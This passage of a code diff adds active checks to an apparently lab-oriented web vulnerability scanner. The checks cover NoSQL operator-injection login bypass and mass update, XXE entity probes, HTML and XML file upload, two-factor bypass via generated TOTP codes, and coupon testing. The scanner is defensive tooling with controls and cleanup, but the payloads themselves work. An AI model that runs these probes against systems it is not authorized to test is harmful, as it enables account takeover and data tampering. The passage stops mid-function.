@@ -41,9 +41,12 @@ from __future__ import annotations
 
 import asyncio
 import base64
+import hashlib
+import hmac
 import json
 import re
 import secrets as _secrets
+import struct
 import time
 from datetime import datetime, timezone
 from typing import Any, Dict, List, Optional, Tuple
@@ -81,6 +84,51 @@ _USER_COLLECTION_RE = re.compile(
 _CART_ID_KEYS = ("bid", "basketid", "basket_id", "cartid", "cart_id")
 _CATALOG_SEGMENTS = ("products", "items", "catalog", "goods", "listings")
 _FEEDBACK_SEGMENTS = ("feedbacks", "feedback", "reviews", "comments")
+
+_TWO_FACTOR_SEGMENTS = ("2fa", "mfa", "totp", "two-factor", "twofactor")
+_UPLOAD_SEGMENTS = ("upload", "uploads", "file-upload", "fileupload")
+_XXE_POST_SEGMENTS = ("complaints", "complaint", "feedbacks", "feedback",
+                      "reviews", "comments", "contact", "support",
+                      "tickets", "ticket", "import", "xml")
+_REVIEW_SEGMENTS = ("reviews", "comments", "feedbacks", "feedback")
+
+
+def _totp_code(secret_b32: str, when: Optional[float] = None) -> str:
+    """RFC 6238 TOTP (SHA-1, 30s, 6 digits) for a base32 secret.
+
+    The secret belongs to a disposable account the scanner enrolled;
+    it is used in-memory only and never stored in findings.
+    """
+    cleaned = re.sub(r"[^A-Z2-7]", "", str(secret_b32 or "").upper())
+    cleaned += "=" * (-len(cleaned) % 8)
+    key = base64.b32decode(cleaned)
+    counter = int((when if when is not None else time.time()) // 30)
+    digest = hmac.new(key, struct.pack(">Q", counter),
+                      hashlib.sha1).digest()
+    off = digest[-1] & 0x0F
+    code = (struct.unpack(">I", digest[off:off + 4])[0]
+            & 0x7FFFFFFF) % 1_000_000
+    return f"{code:06d}"
+
+
+def _record_list(body: str) -> Optional[List[Any]]:
+    """First JSON record list in a response body (data/items/root)."""
+    try:
+        data = json.loads(body or "")
+    except ValueError:
+        return None
+    if isinstance(data, list):
+        return data
+    if isinstance(data, dict):
+        for key in ("data", "items", "results", "records", "orders",
+                    "reviews"):
+            if isinstance(data.get(key), list):
+                return data[key]
+        for value in data.values():
+            if isinstance(value, list):
+                return value
+    return None
+
 
 
 def _jwt_claims(token: str) -> Dict[str, Any]:
@@ -633,6 +681,18 @@ class AuthFlowScanner(BaseScanner):
             if ident_a:
                 await guarded("catalog_tamper", self._check_catalog_tamper(
                     session, endpoints, ident_a))
+            if ident_a:
+                await guarded("two_factor", self._check_two_factor(
+                    session, endpoints, login, ident_a))
+                await guarded("coupon", self._check_coupon(
+                    session, endpoints, ident_a, ident_b))
+                await guarded("upload", self._check_upload(
+                    session, endpoints, ident_a))
+                await guarded("xxe_content_type",
+                              self._check_xxe_content_type(
+                                  session, endpoints, ident_a))
+                await guarded("nosql", self._check_nosql(
+                    session, endpoints, login, ident_a))
             await guarded("templated_sqli", self._check_templated_sqli(
                 session, endpoints, token_a))
             await guarded("login_sqli",
@@ -1460,6 +1520,1061 @@ class AuthFlowScanner(BaseScanner):
                 "proof_attached": True,
             },
         ))
+
+    # -- Wave16 active classes -------------------------------------------
+    async def _req_raw(self, session, method: str, url: str,
+                       headers: Optional[Dict[str, str]] = None,
+                       data: Optional[bytes] = None,
+                       content_type: str = "") -> Tuple[int, Dict[str, str], str]:
+        hdrs = dict(headers or {})
+        if content_type:
+            hdrs["Content-Type"] = content_type
+        delay = float(getattr(self._settings, "delay", 0.0) or 0.0)
+        if delay > 0:
+            await asyncio.sleep(delay)
+        try:
+            async with session.request(
+                method, url, headers=hdrs, data=data,
+                proxy=self._get_proxy(), allow_redirects=False,
+            ) as resp:
+                raw = await read_body_capped(resp, _MAX_BODY)
+                return (int(resp.status),
+                        {str(k).lower(): str(v)
+                         for k, v in resp.headers.items()},
+                        raw.decode("utf-8", errors="replace"))
+        except (aiohttp.ClientError, asyncio.TimeoutError, OSError):
+            return 0, {}, ""
+
+    def _proof_finding(self, *, title: str, description: str,
+                       evidence: str, url: str, remediation: str,
+                       cwe: str, check_id: str, validator: str,
+                       request: Dict[str, Any], response: Dict[str, Any],
+                       delta: str, confidence: str = "VERIFIED",
+                       severity: Severity = Severity.HIGH) -> None:
+        self._add_finding(Finding(
+            severity=severity, confidence=confidence,
+            category="auth_flow", title=title, description=description,
+            evidence=evidence, url=url, remediation=remediation,
+            metadata={
+                "cwe": cwe, "check_id": check_id,
+                "proof": {
+                    "validator": validator,
+                    "verified_at": datetime.now(timezone.utc).isoformat(),
+                    "request": request, "response": response,
+                    "observed_delta": delta,
+                },
+                "proof_attached": True,
+            },
+        ))
+
+    def _auth_headers(self, ident) -> Dict[str, str]:
+        return {**self._anon_headers(), **self._bearer(ident["token"])}
+
+    # -- NoSQL operator injection -----------------------------------------
+    async def _check_nosql(self, session, endpoints, login, ident_a) -> None:
+        auth = self._auth_headers(ident_a)
+        nonexistent = "wr-nonexistent-" + _secrets.token_hex(4)
+        # (a) Operator-object filter on a collection GET.
+        candidates = []
+        for ep in endpoints:
+            if ep.method != "GET" or "{" in ep.path:
+                continue
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            params = [str(x) for x in ep.params]
+            filter_params = [x for x in params if x.lower() in (
+                "id", "q", "query", "search", "name", "email", "title",
+                "author", "user", "username")]
+            if filter_params or any(x in segs for x in (
+                    "orders", "reviews", "products", "search", "users")):
+                candidates.append((ep, filter_params or ["id"]))
+        seen_paths = set()
+        for ep, params in candidates[:8]:
+            if ep.path in seen_paths:
+                continue
+            seen_paths.add(ep.path)
+            param = params[0]
+            sep = "&" if "?" in ep.url else "?"
+            base_status, _, base_body = await self._req(
+                session, "GET",
+                f"{ep.url}{sep}{param}={quote(nonexistent)}",
+                headers=auth)
+            base_records = _record_list(base_body)
+            if base_records is None or len(base_records) != 0:
+                continue  # param ignored or not a record collection
+            eq_status, _, eq_body = await self._req(
+                session, "GET",
+                f"{ep.url}{sep}{param}[$eq]={quote(nonexistent)}",
+                headers=auth)
+            eq_records = _record_list(eq_body)
+            if eq_records:
+                continue  # $eq control also returns records: not proof
+            ne_status, _, ne_body = await self._req(
+                session, "GET",
+                f"{ep.url}{sep}{param}[$ne]={quote(nonexistent)}",
+                headers=auth)
+            ne_records = _record_list(ne_body)
+            if ne_status == 200 and ne_records:
+                self._proof_finding(
+                    title=f"NoSQL operator injection (filter bypass): {ep.path}",
+                    description=(
+                        f"A nonexistent exact {param} and an $eq operator "
+                        f"control returned no records from {ep.path}, but "
+                        f"an $ne operator object returned "
+                        f"{len(ne_records)} record(s). User input reaches "
+                        "a document query as an operator object, so "
+                        "filters can be bypassed/widened at will."),
+                    evidence=(
+                        f"GET {ep.path}?{param}=<nonexistent> -> "
+                        f"HTTP {base_status}, 0 records\n"
+                        f"GET {ep.path}?{param}[$eq]=<nonexistent> -> "
+                        f"HTTP {eq_status}, 0 records\n"
+                        f"GET {ep.path}?{param}[$ne]=<nonexistent> -> "
+                        f"HTTP {ne_status}, {len(ne_records)} records"),
+                    url=ep.url,
+                    remediation="Coerce filter values to scalars "
+                                "(string/number) server-side; reject "
+                                "object/array values for scalar fields "
+                                "and use parameterized query builders.",
+                    cwe="CWE-943", check_id="nosql_operator_filter",
+                    validator="nosql_operator_differential",
+                    request={"method": "GET", "url": ep.url,
+                             "param": param, "operator": "$ne"},
+                    response={"baseline_status": base_status,
+                              "eq_control_status": eq_status,
+                              "ne_status": ne_status,
+                              "ne_record_count": len(ne_records)},
+                    delta="exact/$eq controls empty, $ne returned records")
+                break
+        # (b) Operator-id mass update on a reviews/comments collection.
+        await self._check_nosql_mass_update(session, endpoints, ident_a)
+        # (c) Operator-object login bypass.
+        if login is not None:
+            bad_status, _, bad_body = await self._req(
+                session, "POST", login.url, headers=self._anon_headers(),
+                json_body={"email": nonexistent + "@example.invalid",
+                           "username": nonexistent,
+                           "password": "wr-wrong-" + _secrets.token_hex(4)})
+            if extract_token(bad_body):
+                return  # login accepts anything; not a NoSQL differential
+            op_status, _, op_body = await self._req(
+                session, "POST", login.url, headers=self._anon_headers(),
+                json_body={"email": {"$ne": None},
+                           "username": {"$ne": None},
+                           "password": {"$ne": None}})
+            if op_status in (200, 201) and extract_token(op_body):
+                self._proof_finding(
+                    title=f"NoSQL operator injection (login bypass): {login.path}",
+                    description=(
+                        "Login with operator objects "
+                        "({\"$ne\": null} for identity and password) "
+                        "issued a session token, while a nonexistent "
+                        "credential control was rejected. Authentication "
+                        "queries accept operator objects."),
+                    evidence=(
+                        f"POST {login.path} nonexistent credentials -> "
+                        f"HTTP {bad_status}, no token\n"
+                        f"POST {login.path} operator-object credentials "
+                        f"-> HTTP {op_status}, token issued (redacted)"),
+                    url=login.url,
+                    remediation="Type-check credential fields as strings "
+                                "before querying; reject object values.",
+                    cwe="CWE-943", check_id="nosql_login_bypass",
+                    validator="nosql_operator_differential",
+                    request={"method": "POST", "url": login.url,
+                             "identity": "operator object"},
+                    response={"control_status": bad_status,
+                              "operator_status": op_status,
+                              "token_issued": True},
+                    delta="control rejected, operator login issued token",
+                    severity=Severity.CRITICAL)
+
+    async def _check_nosql_mass_update(self, session, endpoints,
+                                       ident_a) -> None:
+        auth = self._auth_headers(ident_a)
+        update_ep = None
+        read_urls: List[str] = []
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if not any(x in _REVIEW_SEGMENTS for x in segs):
+                continue
+            if ep.method in ("PATCH", "PUT") and "{" not in ep.path:
+                update_ep = update_ep or ep
+            if ep.method == "GET":
+                if "{" not in ep.path:
+                    if ep.url not in read_urls:
+                        read_urls.append(ep.url)
+                elif ep.path.count("{") == 1:
+                    # Templated parent collection (…/{id}/reviews):
+                    # read-only parent ids 1..3 locate a populated
+                    # collection for read-back.
+                    for parent_id in ("1", "2", "3"):
+                        url = re.sub(r"\{[^}]+\}", parent_id, ep.url,
+                                     count=1)
+                        if url not in read_urls:
+                            read_urls.append(url)
+        if update_ep is None or not read_urls:
+            self._log("NoSQL mass-update skipped: no update/read pair")
+            return
+        # Read back the same collection we update: a reviews update
+        # verified against a feedbacks read-back proves nothing (and
+        # restore would write foreign values into reviews).
+        update_seg = [x.lower() for x in update_ep.path.split("/") if x][-1]
+        read_urls.sort(key=lambda u: 0 if update_seg in
+                       [x.lower() for x in urlparse(u).path.split("/")
+                        if x] else 1)
+        read_url = read_urls[0]
+
+        async def read_entries():
+            status, _, body = await self._req(
+                session, "GET", read_url, headers=auth)
+            records = _record_list(body) if status == 200 else None
+            entries = []
+            for rec in records or []:
+                if isinstance(rec, dict):
+                    rec_id = rec.get("id", rec.get("_id"))
+                    text_key = next(
+                        (k for k in ("message", "comment", "text", "body")
+                         if isinstance(rec.get(k), str)), None)
+                    if rec_id is not None and text_key:
+                        entries.append((rec_id, text_key, rec[text_key]))
+            return entries
+
+        originals = []
+        for candidate_url in read_urls[:6]:
+            read_url = candidate_url
+            originals = await read_entries()
+            if len(originals) >= 2:
+                break
+        if len(originals) < 2:
+            self._log("NoSQL mass-update skipped: <2 readable entries")
+            return
+        text_key = originals[0][1]
+        control_canary = "wr-nosql-ctl-" + _secrets.token_hex(4)
+        await self._req(
+            session, update_ep.method, update_ep.url, headers=auth,
+            json_body={"id": {"$eq": -999999999}, text_key: control_canary})
+        after_control = await read_entries()
+        if any(text == control_canary for _, _, text in after_control):
+            return  # $eq control mutated rows: oracle unreliable
+        canary = "wr-nosql-" + _secrets.token_hex(6)
+        status, _, _ = await self._req(
+            session, update_ep.method, update_ep.url, headers=auth,
+            json_body={"id": {"$ne": -1}, text_key: canary})
+        after = await read_entries()
+        changed = [eid for eid, _, text in after if text == canary]
+        # Restore every original, proof or not.
+        restored = 0
+        for eid, key, text in originals:
+            r_status, _, _ = await self._req(
+                session, update_ep.method, update_ep.url, headers=auth,
+                json_body={"id": eid, key: text})
+            if r_status in (200, 201, 204):
+                restored += 1
+        if status not in (200, 201, 204) or len(changed) < 2:
+            return
+        self._proof_finding(
+            title=f"NoSQL operator injection (mass update): {update_ep.path}",
+            description=(
+                f"{update_ep.method} {update_ep.path} with an operator "
+                "object id ({\"$ne\": -1}) rewrote "
+                f"{len(changed)} collection entries to a canary value; "
+                "an $eq-nonexistent control changed none. Original "
+                f"values were restored ({restored}/{len(originals)})."),
+            evidence=(
+                f"{update_ep.method} {update_ep.path} id=$eq-nonexistent "
+                "-> 0 entries changed\n"
+                f"{update_ep.method} {update_ep.path} id=$ne:-1 -> "
+                f"HTTP {status}, {len(changed)} entries canaried\n"
+                f"restore single-id updates -> {restored} ok"),
+            url=update_ep.url,
+            remediation="Coerce id to a scalar server-side and scope "
+                        "updates to the authenticated owner; reject "
+                        "operator objects in id fields.",
+            cwe="CWE-943", check_id="nosql_operator_mass_update",
+            validator="nosql_operator_differential",
+            request={"method": update_ep.method, "url": update_ep.url,
+                     "id": {"$ne": -1}},
+            response={"status": status, "entries_changed": len(changed),
+                      "restored": restored},
+            delta="operator id rewrote multiple entries; control none")
+
+    # -- XXE (content-type switch) -----------------------------------------
+    async def _xxe_probe(self, session, send_xml) -> Optional[Dict[str, Any]]:
+        """Benign / internal-entity / external-entity XML differential.
+
+        ``send_xml(body) -> (status, body)``. External entity points at
+        a nonexistent canary path only -- no real file is ever read.
+        Returns proof dict when internal expansion is observed and the
+        parser also attempts external resolution (error differential),
+        or internal expansion alone with a rejected benign control.
+        """
+        canary = "wrxxe" + _secrets.token_hex(6)
+        ext_name = "wr-xxe-nonexistent-" + _secrets.token_hex(4)
+        benign = ('<?xml version="1.0"?>'
+                  "<root><message>wr-benign</message></root>")
+        internal = (
+            '<?xml version="1.0"?>'
+            f'<!DOCTYPE root [<!ENTITY wrxxe "{canary}">]>'
+            "<root><message>&wrxxe;</message></root>")
+        external = (
+            '<?xml version="1.0"?>'
+            f'<!DOCTYPE root [<!ENTITY wrxxe SYSTEM '
+            f'"file:///{ext_name}">]>'
+            "<root><message>&wrxxe;</message></root>")
+        benign_status, benign_body = await send_xml(benign)
+        if canary in benign_body:
+            return None
+        int_status, int_body = await send_xml(internal)
+        if canary not in int_body:
+            return None
+        ext_status, ext_body = await send_xml(external)
+        external_attempted = (
+            ext_name in ext_body
+            or (ext_status >= 400 and int_status < 400
+                and benign_status < 400))
+        return {"canary": canary, "benign_status": benign_status,
+                "internal_status": int_status,
+                "external_status": ext_status,
+                "external_attempted": bool(external_attempted)}
+
+    async def _check_xxe_content_type(self, session, endpoints,
+                                      ident_a) -> None:
+        auth = self._auth_headers(ident_a)
+        seen = set()
+        for ep in endpoints:
+            if ep.method != "POST" or "{" in ep.path or ep.path in seen:
+                continue
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if not any(x in _XXE_POST_SEGMENTS for x in segs):
+                continue
+            seen.add(ep.path)
+
+            async def send_xml(body_text, _ep=ep):
+                status, _, resp_body = await self._req_raw(
+                    session, "POST", _ep.url, headers=auth,
+                    data=body_text.encode(),
+                    content_type="application/xml")
+                return status, resp_body
+
+            proof = await self._xxe_probe(session, send_xml)
+            if not proof:
+                continue
+            self._proof_finding(
+                title=f"XXE via XML content-type switch: {ep.path}",
+                description=(
+                    f"POST {ep.path} parses application/xml and expands "
+                    "DTD entities: an internal-entity canary was "
+                    "reflected in the response"
+                    + (" and an external entity pointing at a "
+                       "nonexistent canary path produced a distinct "
+                       "parser error, proving external resolution is "
+                       "attempted (no real file was read)."
+                       if proof["external_attempted"] else
+                       " (external resolution not confirmed).")),
+                evidence=(
+                    f"POST {ep.path} benign XML -> "
+                    f"HTTP {proof['benign_status']}\n"
+                    f"POST {ep.path} internal-entity XML -> "
+                    f"HTTP {proof['internal_status']}, canary reflected\n"
+                    f"POST {ep.path} external-entity (nonexistent "
+                    f"canary path) -> HTTP {proof['external_status']}"),
+                url=ep.url,
+                remediation="Disable DTD processing/external entities "
+                            "in the XML parser (disallow DOCTYPE), or "
+                            "reject XML on JSON endpoints.",
+                cwe="CWE-611", check_id="xxe_content_type_switch",
+                validator="xxe_entity_differential",
+                request={"method": "POST", "url": ep.url,
+                         "content_type": "application/xml"},
+                response=proof,
+                delta="internal entity canary expanded"
+                      + ("; external resolution attempted"
+                         if proof["external_attempted"] else ""))
+            return
+
+    # -- File upload + XXE via upload ---------------------------------------
+    async def _check_upload(self, session, endpoints, ident_a) -> None:
+        auth = self._auth_headers(ident_a)
+        target = self._get_target_url() or ""
+        origin = "{0.scheme}://{0.netloc}".format(urlparse(target))
+        candidates: List[str] = []
+        seen = set()
+
+        def add(url: str) -> None:
+            if url and url not in seen and "{" not in url:
+                seen.add(url)
+                candidates.append(url)
+
+        prefixes = {""}
+        for ep in endpoints:
+            segs = [x for x in ep.path.split("/") if x]
+            if segs and segs[0].lower() in ("rest", "api", "v1", "v2"):
+                prefixes.add("/" + segs[0])
+            if ep.method in ("POST", "PUT") and any(
+                    x in ep.path.lower() for x in _UPLOAD_SEGMENTS):
+                add(ep.url)
+        for prefix in sorted(prefixes):
+            for name in ("file-upload", "upload", "uploads",
+                         "file/upload", "files/upload"):
+                add(origin + prefix + "/" + name)
+        canary = "wr-upload-" + _secrets.token_hex(6)
+        boundary = "----wr" + _secrets.token_hex(8)
+
+        def multipart(filename: str, content: bytes,
+                      field: str = "file") -> bytes:
+            head = (f"--{boundary}\r\n"
+                    f'Content-Disposition: form-data; name="{field}"; '
+                    f'filename="{filename}"\r\n'
+                    "Content-Type: application/octet-stream\r\n\r\n")
+            return (head.encode() + content
+                    + f"\r\n--{boundary}--\r\n".encode())
+
+        async def upload(url: str, filename: str, content: bytes):
+            return await self._req_raw(
+                session, "POST", url, headers=auth,
+                data=multipart(filename, content),
+                content_type=f"multipart/form-data; boundary={boundary}")
+
+        upload_url = None
+        benign_status = 0
+        for url in candidates[:14]:
+            status, _, body = await upload(
+                url, f"{canary}.txt", f"benign {canary}".encode())
+            if status in (200, 201, 204):
+                upload_url, benign_status = url, status
+                break
+            # A type/size rejection still proves an upload handler.
+            if status in (400, 413, 415, 422) and re.search(
+                    r"file|upload|type|extension|size", body, re.I):
+                upload_url, benign_status = url, status
+                break
+        if upload_url is None:
+            return
+        path = urlparse(upload_url).path
+        # Dangerous type: HTML canary, then retrieval.
+        html_name = f"{canary}.html"
+        html_status, _, html_body = await upload(
+            upload_url, html_name,
+            f"<html><body>{canary}</body></html>".encode())
+        retrieved_url, retrieved_status, retrieved_ctype = "", 0, ""
+        if html_status in (200, 201, 204):
+            locations = []
+            try:
+                data = json.loads(html_body or "{}")
+                stack = [data]
+                while stack:
+                    cur = stack.pop()
+                    if isinstance(cur, dict):
+                        for k, v in cur.items():
+                            if isinstance(v, str) and (
+                                    v.startswith("/") or "://" in v):
+                                locations.append(v)
+                            elif isinstance(v, (dict, list)):
+                                stack.append(v)
+                    elif isinstance(cur, list):
+                        stack.extend(cur)
+            except ValueError:
+                pass
+            locations += [f"/uploads/{html_name}", f"/upload/{html_name}",
+                          f"/files/{html_name}"]
+            for loc in locations[:6]:
+                url = urljoin(origin + "/", loc)
+                if urlparse(url).netloc != urlparse(origin).netloc:
+                    continue
+                r_status, r_headers, r_body = await self._req(
+                    session, "GET", url, headers=self._anon_headers())
+                if r_status == 200 and canary in r_body:
+                    retrieved_url, retrieved_status = url, r_status
+                    retrieved_ctype = r_headers.get("content-type", "")
+                    break
+            if retrieved_url:
+                self._proof_finding(
+                    title=f"Unrestricted file upload (HTML retrievable): {path}",
+                    description=(
+                        f"POST {path} accepted an .html canary file and "
+                        "it is retrievable over HTTP with its content "
+                        f"intact (Content-Type: {retrieved_ctype or 'n/a'}"
+                        "). Uploaded active content can be served to "
+                        "victims (stored XSS / content spoofing); "
+                        "executable types may also be accepted."),
+                    evidence=(
+                        f"POST {path} benign .txt -> HTTP {benign_status}\n"
+                        f"POST {path} .html canary -> HTTP {html_status}\n"
+                        f"GET uploaded file -> HTTP {retrieved_status}, "
+                        "canary present"),
+                    url=upload_url,
+                    remediation="Allowlist file types by content, store "
+                                "uploads outside the web root with "
+                                "random names, and serve them with a "
+                                "safe Content-Type / "
+                                "Content-Disposition: attachment.",
+                    cwe="CWE-434", check_id="upload_unrestricted_type",
+                    validator="upload_canary_retrieval",
+                    request={"method": "POST", "url": upload_url,
+                             "filename": "<canary>.html"},
+                    response={"benign_status": benign_status,
+                              "html_status": html_status,
+                              "retrieved_status": retrieved_status,
+                              "retrieved_content_type": retrieved_ctype},
+                    delta="HTML canary accepted and retrievable")
+            else:
+                self._proof_finding(
+                    title=f"File upload accepts HTML type: {path}",
+                    description=(
+                        f"POST {path} accepted an .html canary file "
+                        f"(HTTP {html_status}) but retrieval could not "
+                        "be confirmed, so impact is unproven."),
+                    evidence=f"POST {path} .html canary -> "
+                             f"HTTP {html_status}",
+                    url=upload_url,
+                    remediation="Allowlist file types by content "
+                                "server-side.",
+                    cwe="CWE-434", check_id="upload_unrestricted_type",
+                    validator="upload_canary_retrieval",
+                    request={"method": "POST", "url": upload_url,
+                             "filename": "<canary>.html"},
+                    response={"html_status": html_status,
+                              "retrieved": False},
+                    delta="HTML accepted, retrieval unconfirmed",
+                    confidence="LIKELY", severity=Severity.MEDIUM)
+        # XXE via XML upload.
+        async def send_xml(body_text: str):
+            status, _, resp_body = await upload(
+                upload_url, f"{canary}.xml", body_text.encode())
+            return status, resp_body
+
+        proof = await self._xxe_probe(session, send_xml)
+        if proof:
+            self._proof_finding(
+                title=f"XXE via XML file upload: {path}",
+                description=(
+                    f"XML uploaded to {path} is parsed with DTD entity "
+                    "expansion: an internal-entity canary was reflected"
+                    + (" and external resolution was attempted against "
+                       "a nonexistent canary path (no real file read)."
+                       if proof["external_attempted"] else ".")),
+                evidence=(
+                    f"POST {path} benign XML file -> "
+                    f"HTTP {proof['benign_status']}\n"
+                    f"POST {path} internal-entity XML -> "
+                    f"HTTP {proof['internal_status']}, canary reflected\n"
+                    f"POST {path} external-entity XML -> "
+                    f"HTTP {proof['external_status']}"),
+                url=upload_url,
+                remediation="Disable DTD/external entities in the XML "
+                            "parser; reject XML uploads unless required.",
+                cwe="CWE-611", check_id="xxe_xml_upload",
+                validator="xxe_entity_differential",
+                request={"method": "POST", "url": upload_url,
+                         "filename": "<canary>.xml"},
+                response=proof,
+                delta="uploaded XML entity canary expanded")
+        # Oversize: bounded 200KB probe (not a DoS attempt).
+        big_status, _, _ = await upload(
+            upload_url, f"{canary}-big.txt", b"A" * 200_000)
+        if big_status in (200, 201, 204):
+            self._proof_finding(
+                title=f"File upload size limit not enforced at 200KB: {path}",
+                description=(
+                    f"POST {path} accepted a 200KB file. If the "
+                    "application advertises or expects a smaller limit "
+                    "(common for avatars/complaint attachments), the "
+                    "limit is not enforced server-side; unbounded "
+                    "uploads enable storage exhaustion."),
+                evidence=f"POST {path} 200KB .txt -> HTTP {big_status}",
+                url=upload_url,
+                remediation="Enforce a server-side maximum upload size "
+                            "appropriate to the feature.",
+                cwe="CWE-400", check_id="upload_size_unenforced",
+                validator="upload_size_probe",
+                request={"method": "POST", "url": upload_url,
+                         "size_bytes": 200_000},
+                response={"status": big_status},
+                delta="200KB upload accepted",
+                confidence="LIKELY", severity=Severity.MEDIUM)
+
+    # -- Two-factor authentication ------------------------------------------
+    async def _check_two_factor(self, session, endpoints, login,
+                                ident_a) -> None:
+        auth = self._auth_headers(ident_a)
+        eps: Dict[str, _Endpoint] = {}
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if not any(x in _TWO_FACTOR_SEGMENTS for x in segs):
+                continue
+            for action in ("setup", "verify", "disable", "status"):
+                if action in segs and action not in eps:
+                    eps[action] = ep
+        if "setup" not in eps or login is None:
+            self._log(f"2FA skipped: endpoints={sorted(eps)}")
+            return
+        password = ident_a["password"]
+        if "status" in eps:
+            _, _, body = await self._req(
+                session, "GET", eps["status"].url, headers=auth)
+            if re.search(r'"(?:setup|enabled|twoFactor|mfa)"\s*:\s*true',
+                         body or ""):
+                return  # already enabled: never touch existing 2FA
+        status, _, body = await self._req(
+            session, "POST", eps["setup"].url, headers=auth,
+            json_body={"password": password})
+        if status not in (200, 201):
+            self._log(f"2FA setup rejected: HTTP {status}")
+            return
+        try:
+            data = json.loads(body or "{}")
+        except ValueError:
+            return
+        secret = _find_key_recursive(
+            data, {"secret", "totpsecret", "otpsecret", "totp_secret"})
+        setup_token = _find_key_recursive(
+            data, {"setuptoken", "setup_token", "token"})
+        if not isinstance(secret, str) or not secret:
+            self._log("2FA setup returned no TOTP secret field")
+            return
+        try:
+            code = _totp_code(secret)
+        except Exception:
+            return
+        confirm = {"password": password, "initialToken": code,
+                   "totpToken": code, "token": code, "code": code}
+        if isinstance(setup_token, str) and setup_token:
+            confirm["setupToken"] = setup_token
+        status, _, _ = await self._req(
+            session, "POST", eps["setup"].url, headers=auth,
+            json_body=confirm)
+        if status not in (200, 201, 204):
+            self._log(f"2FA confirm rejected: HTTP {status}")
+            return
+        # 2FA now enabled on the disposable account. Fresh login must
+        # demand the second factor; cleanup (disable) runs regardless.
+        fresh_token, login_body = await self._login_isolated(
+            login, ident_a["username"], password, ident_a["email"])
+        tmp_token = ""
+        try:
+            parsed = json.loads(login_body or "{}")
+            found = _find_key_recursive(
+                parsed, {"tmptoken", "tmp_token", "temporarytoken"})
+            tmp_token = found if isinstance(found, str) else ""
+        except ValueError:
+            pass
+        profile = self._find_profile(endpoints)
+        bypass = ""
+        verify_statuses: Dict[str, int] = {}
+        if fresh_token and not tmp_token:
+            # Full token issued despite enabled 2FA. Confirm it works.
+            if profile is not None:
+                p_status, _, _ = await self._req(
+                    session, "GET", profile.url,
+                    headers={**self._anon_headers(),
+                             **self._bearer(fresh_token)})
+                if p_status == 200:
+                    bypass = "not_enforced"
+            else:
+                bypass = "not_enforced"
+        elif tmp_token and "verify" in eps:
+            wrong = "000000" if _totp_code(secret) != "000000" else "111111"
+            for label, attempt in (("empty", ""), ("wrong", wrong)):
+                v_status, _, v_body = await self._req(
+                    session, "POST", eps["verify"].url,
+                    headers=self._anon_headers(),
+                    json_body={"tmpToken": tmp_token,
+                               "totpToken": attempt, "token": attempt,
+                               "code": attempt})
+                verify_statuses[label] = v_status
+                if v_status in (200, 201) and extract_token(v_body):
+                    bypass = f"verify_accepts_{label}"
+                    fresh_token = extract_token(v_body)
+                    break
+            if not bypass:
+                # Positive control: correct code completes login.
+                v_status, _, v_body = await self._req(
+                    session, "POST", eps["verify"].url,
+                    headers=self._anon_headers(),
+                    json_body={"tmpToken": tmp_token,
+                               "totpToken": _totp_code(secret),
+                               "token": _totp_code(secret),
+                               "code": _totp_code(secret)})
+                verify_statuses["correct"] = v_status
+                if extract_token(v_body):
+                    fresh_token = extract_token(v_body)
+        # Cleanup: disable 2FA on the disposable account.
+        disable_status = 0
+        if "disable" in eps:
+            for token in (fresh_token, ident_a["token"]):
+                if not token:
+                    continue
+                disable_status, _, _ = await self._req(
+                    session, "POST", eps["disable"].url,
+                    headers={**self._anon_headers(),
+                             **self._bearer(token)},
+                    json_body={"password": password,
+                               "totpToken": _totp_code(secret),
+                               "token": _totp_code(secret)})
+                if disable_status in (200, 201, 204):
+                    break
+        if not bypass:
+            return
+        titles = {
+            "not_enforced": "Two-factor authentication not enforced at login",
+            "verify_accepts_empty":
+                "Two-factor verify accepts an empty code",
+            "verify_accepts_wrong":
+                "Two-factor verify accepts a wrong code",
+        }
+        self._proof_finding(
+            title=f"{titles[bypass]}: {eps['setup'].path}",
+            description=(
+                "2FA was enrolled and confirmed on a disposable "
+                "account (TOTP secret used in-memory only, never "
+                "stored). A fresh password login then "
+                + ("issued a full session token that accessed the "
+                   "profile without any second factor."
+                   if bypass == "not_enforced" else
+                   "completed the second-factor step with an "
+                   f"{bypass.rsplit('_', 1)[-1]} code.")
+                + f" 2FA was disabled afterwards (HTTP {disable_status})."),
+            evidence=(
+                f"POST {eps['setup'].path} enroll+confirm -> enabled\n"
+                f"POST {login.path} fresh login -> "
+                + ("full token, profile HTTP 200"
+                   if bypass == "not_enforced" else
+                   f"tmpToken; verify statuses {verify_statuses}")
+                + f"\nPOST disable -> HTTP {disable_status}"),
+            url=eps["setup"].url,
+            remediation="Require a valid TOTP/recovery code before "
+                        "issuing a full session; reject empty/wrong "
+                        "codes and rate-limit verify attempts.",
+            cwe="CWE-308", check_id="two_factor_bypass",
+            validator="two_factor_enrollment_differential",
+            request={"method": "POST", "url": login.url,
+                     "identity": "disposable account with 2FA enabled"},
+            response={"bypass": bypass,
+                      "verify_statuses": verify_statuses,
+                      "disable_status": disable_status},
+            delta=f"2FA bypass class: {bypass}",
+            severity=Severity.CRITICAL)
+
+    async def _login_isolated(self, login, username, password, email):
+        timeout = aiohttp.ClientTimeout(
+            total=min(float(getattr(self._settings, "timeout", 15) or 15),
+                      15.0))
+        async with aiohttp.ClientSession(
+                cookie_jar=aiohttp.CookieJar(unsafe=True),
+                trace_configs=aiohttp_trace_configs(), timeout=timeout,
+                connector=lab_connector(),
+                headers=self._anon_headers()) as session:
+            return await self._login_full(
+                session, login, username, password, email)
+
+    # -- Coupon / business logic ----------------------------------------------
+    def _harvest_coupon_codes(self) -> List[str]:
+        """Coupon-like codes already observed in recon findings.
+
+        Codes are never guessed: only tokens present in exposed-file
+        findings / captured evidence mentioning coupons are tried,
+        plus structured transforms (date/base64) of those tokens.
+        """
+        codes: List[str] = []
+        seen = set()
+        texts: List[str] = []
+        if self._recon is not None:
+            for sr in getattr(self._recon, "scan_results", []) or []:
+                for f in getattr(sr, "findings", []) or []:
+                    blob = " ".join([
+                        str(getattr(f, "title", "") or ""),
+                        str(getattr(f, "url", "") or ""),
+                        str(getattr(f, "evidence", "") or ""),
+                        json.dumps(getattr(f, "metadata", {}) or {},
+                                   default=str)[:4000],
+                    ])
+                    if "coupon" in blob.lower():
+                        texts.append(blob)
+        for text in texts:
+            for token in re.findall(r"[A-Za-z0-9+/=_-]{6,48}", text):
+                low = token.lower()
+                if any(k in low for k in (
